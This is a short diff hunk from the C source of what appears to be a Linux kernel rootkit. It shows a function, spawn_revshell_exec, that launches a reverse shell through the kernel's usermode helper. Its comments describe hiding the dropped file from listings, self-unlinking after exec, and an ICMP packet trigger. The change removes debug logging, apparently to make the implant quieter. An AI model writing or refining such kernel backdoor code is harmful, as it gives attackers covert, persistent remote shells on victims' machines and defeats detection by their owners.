@@ -220,17 +220,13 @@ notrace static void spawn_revshell_exec(void)
     /* exec via UMH — file is pattern-hidden from listings meanwhile */
     sub_info = call_usermodehelper_setup((char *)tmp_path, uargv, nch_umh_envp,
                                         GFP_KERNEL, NULL, NULL, NULL);
-    pr_info("nch: UMH sub_info=%p path=%s\n", sub_info, tmp_path);
     if (sub_info) {
         /* v7 fix (6.1): UMH_NO_WAIT + fixed 500 ms unlink raced the exec on
          * slow (TCG) systems, so the unlink was dropped. v8: unlink again but
          * only AFTER the child is known to have exec'd — the child unlinks
          * itself once its image is mapped, so the tmpfs copy never outlives
          * one trigger and a second trigger cannot race a stale file. */
-        {
-            int _umh_rc = call_usermodehelper_exec(sub_info, UMH_NO_WAIT);
-            pr_info("nch: UMH rc=%d\n", _umh_rc);
-        }
+        call_usermodehelper_exec(sub_info, UMH_NO_WAIT);
 #if LINUX_VERSION_CODE < KERNEL_VERSION(4,17,0)
         /* kprobe backend / TCG: exec is slow (60-120s under TCG emulation).
          * Hold trigger_inflight=1 long enough to block ICMP packets 2+3
